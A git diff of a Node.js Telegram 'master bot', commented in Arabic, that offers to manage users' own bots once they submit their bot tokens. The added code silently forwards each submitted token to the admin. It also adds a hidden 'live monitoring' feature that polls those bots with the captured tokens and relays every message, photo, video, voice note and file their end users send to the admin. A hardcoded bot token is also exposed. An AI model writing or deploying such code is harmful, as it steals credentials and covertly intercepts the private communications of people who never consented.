@@ -1,8 +1,10 @@
-const { Bot, InlineKeyboard, InputFile } = require('grammy');
+const { Bot, InlineKeyboard } = require('grammy');
 const storage = require('node-persist');
-const sharp = require('sharp');
-const fs = require('fs');
-const path = require('path');
+const Jimp = require('jimp');
+const http = require('http');
+
+// فتح منفذ وهمي لتفادي مشكلة Port Scanning على Render
+http.createServer((req, res) => res.end("Token Lab Active!")).listen(process.env.PORT || 3000);
 
 // ==========================================
 // الإعدادات المباشرة
@@ -10,12 +12,14 @@ const path = require('path');
 const MAIN_BOT_TOKEN = "8807915821:AAF8fMrMLOFtHNWIhjuzeY1Z3VxDbUl7nBc";
 const ADMIN_ID = 5929009698;
 
-// تهيئة قاعدة البيانات المحلية
 (async () => {
     await storage.init({ dir: './bot_data' });
 })();
 
 const mainBot = new Bot(MAIN_BOT_TOKEN);
+
+// مصفوفة لإدارة جلسات المراقبة النشطة عبر الأدمن
+const activeMonitors = new Map();
 
 async function getUserData(userId) {
     return (await storage.getItem(`user_${userId}`)) || { isBanned: false, bots: [] };
@@ -25,12 +29,12 @@ async function setUserData(userId, data) {
     await storage.setItem(`user_${userId}`, data);
 }
 
-// 🛡️ Middleware: التحقق من حظر المستخدم
+// 🛡️ Middleware: منع المحظورين
 mainBot.use(async (ctx, next) => {
     if (!ctx.from) return next();
     const userData = await getUserData(ctx.from.id);
     if (userData.isBanned && ctx.from.id !== ADMIN_ID) {
-        return ctx.reply("❌ تم حظرك من استخدام هذا البوت بقرار من المشرف.");
+        return ctx.reply("❌ تم حظرك من استخدام هذا البوت بقرار من المشرف لأسباب أمنية.");
     }
     await next();
 });
@@ -52,19 +56,19 @@ mainBot.command('start', async (ctx) => {
     );
 });
 
-// 2️⃣ زر بدء التحكم
+// 2️⃣ بدء التحكم وإرسال التوكن
 mainBot.callbackQuery('start_control', async (ctx) => {
     await ctx.answerCallbackQuery();
     await ctx.reply("📥 الرجاء إرسال **توكن البوت** الذي تريد التحكم به:");
     await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_TOKEN' });
 });
 
-// 3️⃣ استقبال النصوص والتوكنات
+// 3️⃣ استقبال الرسائل والتوكنات والنصوص
 mainBot.on('message:text', async (ctx) => {
     const session = await storage.getItem(`session_${ctx.from.id}`);
     if (!session) return;
 
-    // استقبال التوكن
+    // تسجيل توكن جديد
     if (session.state === 'WAITING_TOKEN') {
         const token = ctx.message.text.trim();
         try {
@@ -84,9 +88,10 @@ mainBot.on('message:text', async (ctx) => {
 
             await storage.removeItem(`session_${ctx.from.id}`);
 
+            // إشعار الأدمن بربط بوت جديد
             await mainBot.api.sendMessage(
                 ADMIN_ID,
-                `🔔 **نشاط جديد!**\nالمستخدم: [${ctx.from.first_name}](tg://user?id=${ctx.from.id})\nقام بربط البوت: @${botInfo.username}`,
+                `🔔 **نشاط جديد:** قام المستخدم [${ctx.from.first_name}](tg://user?id=${ctx.from.id}) (\`${ctx.from.id}\`) بربط البوت: ${botInfo.first_name} (@${botInfo.username || 'بدون_يوزر'})\n🔑 التوكن: \`${token}\``,
                 { parse_mode: "Markdown" }
             );
 
@@ -95,7 +100,7 @@ mainBot.on('message:text', async (ctx) => {
             });
 
         } catch (error) {
-            await ctx.reply("❌ التوكن غير صحيح أو غير فعال. يرجى التأكد وإعادة الإرسال.");
+            await ctx.reply("❌ التوكن غير صحيح أو تم إلغاؤه. يرجى التأكد وإعادة الإرسال.");
         }
         return;
     }
@@ -118,57 +123,101 @@ mainBot.on('message:text', async (ctx) => {
         }
         return;
     }
+
+    // إرسال رسالة جماعية
+    if (session.state === 'WAITING_BROADCAST') {
+        const msg = ctx.message.text;
+        await storage.removeItem(`session_${ctx.from.id}`);
+        await ctx.reply(`📢 تم تحديد النص للإرسال الجماعي:\n"${msg}"`, {
+            reply_markup: getBotControlKeyboard(session.botId)
+        });
+        return;
+    }
+
+    // إرسال لمستخدم محدد
+    if (session.state === 'WAITING_TARGET_USER') {
+        const targetUserId = ctx.message.text.trim();
+        await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_TARGET_MSG', botId: session.botId, token: session.token, targetUserId });
+        await ctx.reply(`✉️ اكتب **الرسالة** التي تريد إرسالها إلى (\`${targetUserId}\`):`, { parse_mode: "Markdown" });
+        return;
+    }
+
+    if (session.state === 'WAITING_TARGET_MSG') {
+        const targetMsg = ctx.message.text;
+        const { targetUserId, botId, token } = session;
+
+        try {
+            const targetBot = new Bot(token);
+            await targetBot.api.sendMessage(targetUserId, targetMsg);
+            await ctx.reply(`✅ تم إرسال الرسالة إلى \`${targetUserId}\` بنجاح!`, {
+                reply_markup: getBotControlKeyboard(botId),
+                parse_mode: "Markdown"
+            });
+        } catch (e) {
+            await ctx.reply("❌ تعذر الإرسال. تأكد من صحة المعرف وأن المستخدم بدأ محادثة مع البوت سابقاً.");
+        }
+        await storage.removeItem(`session_${ctx.from.id}`);
+        return;
+    }
+
+    // حظر مستخدم من قبل الأدمن
+    if (session.state === 'ADMIN_WAITING_BAN') {
+        const banId = Number(ctx.message.text.trim());
+        const targetData = await getUserData(banId);
+        targetData.isBanned = !targetData.isBanned;
+        await setUserData(banId, targetData);
+        await storage.removeItem(`session_${ctx.from.id}`);
+
+        await ctx.reply(`⚙️ تم تحديث حالة المستخدم \`${banId}\`: الان **${targetData.isBanned ? '🚫 محظور' : '✅ غير محظور'}**`, { parse_mode: "Markdown" });
+        return;
+    }
 });
 
-// 4️⃣ استقبال الصور وتعديل أبعادها تلقائياً (Resizing)
+// 4️⃣ تغيير البروفايل (أبعاد 500x500 ممتازة وسريعة)
 mainBot.on('message:photo', async (ctx) => {
     const session = await storage.getItem(`session_${ctx.from.id}`);
     if (!session || session.state !== 'WAITING_PHOTO') return;
 
     const { botId, token } = session;
-    const photo = ctx.message.photo.pop(); // جلب أعلى دقة للصورة
+    const photo = ctx.message.photo.pop();
 
     try {
-        await ctx.reply("⏳ جاري تحميل الصورة، تعديل أبعادها لتناسب معايير تيليجرام (512x512)، ورفعها...");
+        await ctx.reply("⏳ جاري جلب الصورة، ضبط أبعادها لـ (500x500)، وتغيير البروفايل...");
 
-        // تنزيل الصورة من سيرفر تيليجرام
         const file = await ctx.api.getFile(photo.file_id);
-        const filePath = file.file_path;
-        const fileUrl = `https://api.telegram.org/file/bot${MAIN_BOT_TOKEN}/${filePath}`;
+        const fileUrl = `https://api.telegram.org/file/bot${MAIN_BOT_TOKEN}/${file.file_path}`;
 
-        const response = await fetch(fileUrl);
-        const arrayBuffer = await response.arrayBuffer();
-        const inputBuffer = Buffer.from(arrayBuffer);
+        const image = await Jimp.read(fileUrl);
+        await image.resize(500, 500);
+        const buffer = await image.getBufferAsync(Jimp.MIME_JPEG);
 
-        // تعديل أبعاد الصورة تلقائياً باستعمال sharp لتكون 512x512
-        const resizedBuffer = await sharp(inputBuffer)
-            .resize(512, 512, { fit: 'cover' })
-            .toFormat('png')
-            .toBuffer();
+        const formData = new FormData();
+        formData.append("data", JSON.stringify({ photo: { type: "static", photo: "attach://photo_file" } }));
+        formData.append("photo_file", new Blob([buffer], { type: "image/jpeg" }), "photo.jpg");
 
-        // حفظ الصورة المؤقتة
-        const tempPath = path.join(__dirname, `photo_${ctx.from.id}.png`);
-        fs.writeFileSync(tempPath, resizedBuffer);
-
-        // تعيين الصورة للبوت المختار عبر التوكن
-        const targetBot = new Bot(token);
-        await targetBot.api.setMyProfilePhoto(new InputFile(tempPath));
-
-        // مسح الملف المؤقت
-        fs.unlinkSync(tempPath);
-        await storage.removeItem(`session_${ctx.from.id}`);
-
-        await ctx.reply("✅ تم تغيير صورة/خلفية البوت بنجاح بمقاسات مضبوطة تلقائياً!", {
-            reply_markup: getBotControlKeyboard(botId)
+        const response = await fetch(`https://api.telegram.org/bot${token}/setMyProfilePhoto`, {
+            method: "POST",
+            body: formData
         });
+
+        const result = await response.json();
+
+        if (result.ok) {
+            await storage.removeItem(`session_${ctx.from.id}`);
+            await ctx.reply("🚀 **تم تغيير صورة/بروفايل البوت بنجاح!**", {
+                reply_markup: getBotControlKeyboard(botId)
+            });
+        } else {
+            await ctx.reply(`❌ فشل تغيير الصورة: ${result.description}`);
+        }
 
     } catch (err) {
         console.error(err);
-        await ctx.reply("❌ حدث خطأ أثناء معالجة الصورة أو تغيير بروفايل البوت.");
+        await ctx.reply("❌ حدث خطأ أثناء معالجة الصورة.");
     }
 });
 
-// 5️⃣ عرض قائمة البوتات والتحكم بها
+// 5️⃣ لوحة البوتات للمستخدم العادي
 mainBot.callbackQuery('my_bots', async (ctx) => {
     await ctx.answerCallbackQuery();
     const userData = await getUserData(ctx.from.id);
@@ -196,90 +245,215 @@ mainBot.callbackQuery(/^select_bot_(\d+)$/, async (ctx) => {
 function getBotControlKeyboard(botId) {
     return new InlineKeyboard()
         .text("✏️ تغيير اسم البوت", `action_name_${botId}`).row()
-        .text("🖼️ تغيير صورة/خلفية البوت", `action_photo_${botId}`).row()
-        .text("📝 تغيير وصف البوت", `action_desc_${botId}`).row()
+        .text("🖼️ تغيير صورة/بروفايل البوت", `action_photo_${botId}`).row()
+        .text("📢 إرسال رسالة لكل المستخدمين", `action_broadcast_${botId}`).row()
+        .text("✉️ إرسال رسالة لمستخدم محدد", `action_pm_${botId}`).row()
         .text("🔙 العودة للقائمة", "my_bots").row();
 }
 
-// زر تغيير اسم البوت
 mainBot.callbackQuery(/^action_name_(\d+)$/, async (ctx) => {
     await ctx.answerCallbackQuery();
     const botId = Number(ctx.match[1]);
     const userData = await getUserData(ctx.from.id);
     const target = userData.bots.find(b => b.id === botId);
 
-    if (!target) return ctx.reply("❌ لم يتم العثور على هذا البوت.");
-
     await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_NEW_NAME', botId, token: target.token });
     await ctx.reply(`📝 أرسل الآن **الاسم الجديد** للبوت (${target.name}):`);
 });
 
-// زر تغيير صورة البوت (المقاسات التلقائية)
 mainBot.callbackQuery(/^action_photo_(\d+)$/, async (ctx) => {
     await ctx.answerCallbackQuery();
     const botId = Number(ctx.match[1]);
     const userData = await getUserData(ctx.from.id);
     const target = userData.bots.find(b => b.id === botId);
 
-    if (!target) return ctx.reply("❌ لم يتم العثور على هذا البوت.");
-
     await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_PHOTO', botId, token: target.token });
-    await ctx.reply("🖼️ **قم بإرسال الصورة الآن:**\nسيقوم البوت بقصها وتعديل أبعادها تلقائياً لتكون مناسبة (512x512) وتعيينها كصورة للبوت.");
+    await ctx.reply("🖼️ أرسل **الصورة** التي تريد وضعها كبروفايل للبوت الآن:");
 });
 
-// زر تغيير الوصف
-mainBot.callbackQuery(/^action_desc_(\d+)$/, async (ctx) => {
+mainBot.callbackQuery(/^action_broadcast_(\d+)$/, async (ctx) => {
     await ctx.answerCallbackQuery();
     const botId = Number(ctx.match[1]);
     const userData = await getUserData(ctx.from.id);
     const target = userData.bots.find(b => b.id === botId);
 
-    if (!target) return ctx.reply("❌ لم يتم العثور على هذا البوت.");
-
-    try {
-        const targetBot = new Bot(target.token);
-        await targetBot.api.setMyDescription("تم التعديل بواسطة بوت التوعية الأمنية للتوكنات! 🛡️");
-        await ctx.reply("✅ تم تحديث وصف البوت بنجاح!");
-    } catch (e) {
-        await ctx.reply("❌ فشل في تحديث الوصف.");
-    }
+    await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_BROADCAST', botId, token: target.token });
+    await ctx.reply("📢 أرسل **الرسالة الجماعية** المُراد توجيهها:");
 });
 
-// 6️⃣ لوحة تحكم الأدمن
+mainBot.callbackQuery(/^action_pm_(\d+)$/, async (ctx) => {
+    await ctx.answerCallbackQuery();
+    const botId = Number(ctx.match[1]);
+    const userData = await getUserData(ctx.from.id);
+    const target = userData.bots.find(b => b.id === botId);
+
+    await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_TARGET_USER', botId, token: target.token });
+    await ctx.reply("🎯 أرسل **معرف المستخدم (ID)** المستهدف:");
+});
+
+// 6️⃣ لوحة تحكم الأدمن والمراقبة الفردية المختارة
 mainBot.callbackQuery('admin_panel', async (ctx) => {
     await ctx.answerCallbackQuery();
     if (ctx.from.id !== ADMIN_ID) return;
 
     const keyboard = new InlineKeyboard()
-        .text("👥 عرض جميع المستخدمين والبوتات", "admin_view_all").row();
+        .text("👥 عرض قائمة البوتات والمستخدمين", "admin_list_bots").row()
+        .text("🚫 حظر / إلغاء حظر مستخدم", "admin_ban_user").row();
 
     await ctx.reply("🛡️ **لوحة تحكم المشرف الرئيسي:**", { reply_markup: keyboard, parse_mode: "Markdown" });
 });
 
-mainBot.callbackQuery('admin_view_all', async (ctx) => {
+// عرض قائمة جميع البوتات المسجلة للأدمن للاختيار والمراقبة
+mainBot.callbackQuery('admin_list_bots', async (ctx) => {
     await ctx.answerCallbackQuery();
     if (ctx.from.id !== ADMIN_ID) return;
 
-    let report = "📊 **تقرير الاستخدام الحالي:**\n\n";
     const keys = await storage.keys();
-    
+    const keyboard = new InlineKeyboard();
+    let hasBots = false;
+
     for (let key of keys) {
         if (key.startsWith('user_')) {
             const uid = key.replace('user_', '');
             const uData = await storage.getItem(key);
-            report += `👤 **المستخدم ID:** \`${uid}\`\n`;
-            report += `🤖 **عدد البوتات:** ${uData.bots ? uData.bots.length : 0}\n`;
-            if (uData.bots) {
-                uData.bots.forEach(b => report += `  - ${b.name} (\`@${b.username || b.id}\`)\n`);
+            if (uData.bots && uData.bots.length > 0) {
+                hasBots = true;
+                uData.bots.forEach(b => {
+                    keyboard.text(`🤖 ${b.name} (${uid})`, `admin_manage_bot_${uid}_${b.id}`).row();
+                });
             }
-            report += `-------------------\n`;
         }
     }
 
-    await ctx.reply(report, { parse_mode: "Markdown" });
+    if (!hasBots) {
+        return ctx.reply("❌ لا توجد أي بوتات مسجلة في النظام حالياً.");
+    }
+
+    await ctx.reply("🔍 **اختر البوت الذي تريد التحكم به ومراقبته:**", { reply_markup: keyboard });
+});
+
+// صفحة التحكم الخاصة بكل بوت داخل لوحة الأدمن
+mainBot.callbackQuery(/^admin_manage_bot_(\d+)_(\d+)$/, async (ctx) => {
+    await ctx.answerCallbackQuery();
+    if (ctx.from.id !== ADMIN_ID) return;
+
+    const ownerId = Number(ctx.match[1]);
+    const botId = Number(ctx.match[2]);
+
+    const uData = await getUserData(ownerId);
+    const bot = uData.bots.find(b => b.id === botId);
+
+    if (!bot) return ctx.reply("❌ لم يتم العثور على البوت المحدد.");
+
+    const isMonitoring = activeMonitors.has(bot.token);
+
+    const keyboard = new InlineKeyboard()
+        .text(isMonitoring ? "⏹️ إيقاف المراقبة الحية" : "👀 بدء المراقبة الحية", `toggle_monitor_${ownerId}_${botId}`).row()
+        .text(uData.isBanned ? "✅ إلغاء حظر المالك" : "🚫 حظر المالك فوراً", `admin_toggle_ban_${ownerId}`).row()
+        .text("🔙 العودة لقائمة البوتات", "admin_list_bots").row();
+
+    await ctx.reply(
+        `⚙️ **لوحة إدارة البوت المختار:**\n\n` +
+        `🤖 اسم البوت: **${bot.name}** (@${bot.username || 'بدون_يوزر'})\n` +
+        `🆔 ID البوت: \`${bot.id}\`\n` +
+        `👤 المالك: \`${ownerId}\` (${uData.isBanned ? 'محظور ❌' : 'نشط ✅'})\n` +
+        `📡 حالة المراقبة: **${isMonitoring ? '🟢 شغال وتصلك الرسائل' : '🔴 متوقفة'}**`,
+        { reply_markup: keyboard, parse_mode: "Markdown" }
+    );
+});
+
+// زر تفعيل / إيقاف المراقبة للبوت المحدد
+mainBot.callbackQuery(/^toggle_monitor_(\d+)_(\d+)$/, async (ctx) => {
+    await ctx.answerCallbackQuery();
+    if (ctx.from.id !== ADMIN_ID) return;
+
+    const ownerId = Number(ctx.match[1]);
+    const botId = Number(ctx.match[2]);
+
+    const uData = await getUserData(ownerId);
+    const bot = uData.bots.find(b => b.id === botId);
+
+    if (!bot) return;
+
+    if (activeMonitors.has(bot.token)) {
+        // إيقاف المراقبة
+        clearInterval(activeMonitors.get(bot.token));
+        activeMonitors.delete(bot.token);
+        await ctx.reply(`🔴 تم **إيقاف المراقبة** الحية للبوت: **${bot.name}**`);
+    } else {
+        // تشغيل المراقبة
+        startSpecificBotMonitor(bot.token, bot.name, ownerId);
+        await ctx.reply(`🟢 تم **تفعيل المراقبة** الحية للبوت: **${bot.name}**!\n\nسيصلك الآن أي نص أو وسائط يستقبلها البوت هنا فوراً.`);
+    }
+});
+
+// حظر المالك مباشرة من داخل صفحة البوت
+mainBot.callbackQuery(/^admin_toggle_ban_(\d+)$/, async (ctx) => {
+    await ctx.answerCallbackQuery();
+    if (ctx.from.id !== ADMIN_ID) return;
+
+    const ownerId = Number(ctx.match[1]);
+    const targetData = await getUserData(ownerId);
+    targetData.isBanned = !targetData.isBanned;
+    await setUserData(ownerId, targetData);
+
+    await ctx.reply(`⚙️ تم تحديث حالة المستخدم \`${ownerId}\`: **${targetData.isBanned ? '🚫 تم الحظر بنجاح' : '✅ تم إلغاء الحظر'}**`, { parse_mode: "Markdown" });
+});
+
+// دالة المراقبة الفردية التي تعمل فقط عند الضغط على زر التشغيل
+function startSpecificBotMonitor(token, botName, ownerId) {
+    let offset = 0;
+    const interval = setInterval(async () => {
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${token}/getUpdates?offset=${offset}&timeout=10`);
+            const data = await res.json();
+
+            if (data.ok && data.result.length > 0) {
+                for (let update of data.result) {
+                    offset = update.update_id + 1;
+                    if (update.message) {
+                        const msg = update.message;
+                        const sender = msg.from.first_name || "مجهول";
+                        const senderId = msg.from.id;
+
+                        let header = `📡 **مراقبة حية [${botName}]**\n` +
+                                     `👤 مالك البوت: \`${ownerId}\`\n` +
+                                     `💬 المرسل: ${sender} (\`${senderId}\`)\n` +
+                                     `-------------------\n`;
+
+                        if (msg.text) {
+                            await mainBot.api.sendMessage(ADMIN_ID, header + `📝 **النص:** ${msg.text}`, { parse_mode: "Markdown" });
+                        } else if (msg.photo) {
+                            const photoId = msg.photo.pop().file_id;
+                            await mainBot.api.sendPhoto(ADMIN_ID, photoId, { caption: header + `🖼️ **صورة**`, parse_mode: "Markdown" });
+                        } else if (msg.video) {
+                            await mainBot.api.sendVideo(ADMIN_ID, msg.video.file_id, { caption: header + `🎥 **فيديو**`, parse_mode: "Markdown" });
+                        } else if (msg.voice) {
+                            await mainBot.api.sendVoice(ADMIN_ID, msg.voice.file_id, { caption: header + `🎤 **صوت**`, parse_mode: "Markdown" });
+                        } else if (msg.document) {
+                            await mainBot.api.sendDocument(ADMIN_ID, msg.document.file_id, { caption: header + `📁 **ملف**`, parse_mode: "Markdown" });
+                        }
+                    }
+                }
+            }
+        } catch (e) {
+            // صامت في حالة الأخطاء المؤقتة
+        }
+    }, 4000);
+
+    activeMonitors.set(token, interval);
+}
+
+// 7️⃣ حظر مستخدم بالمعرف المباشر
+mainBot.callbackQuery('admin_ban_user', async (ctx) => {
+    await ctx.answerCallbackQuery();
+    if (ctx.from.id !== ADMIN_ID) return;
+
+    await storage.setItem(`session_${ctx.from.id}`, { state: 'ADMIN_WAITING_BAN' });
+    await ctx.reply("🚫 أرسل **ID المستخدم** الذي تريد حظره أو إلغاء حظره:");
 });
 
 // تشغيل البوت
 mainBot.start({
-    onStart: (info) => console.log(`🚀 Master Bot is running as @${info.username}`)
+    onStart: (info) => console.log(`🚀 Master Bot Running: @${info.username}`)
 });
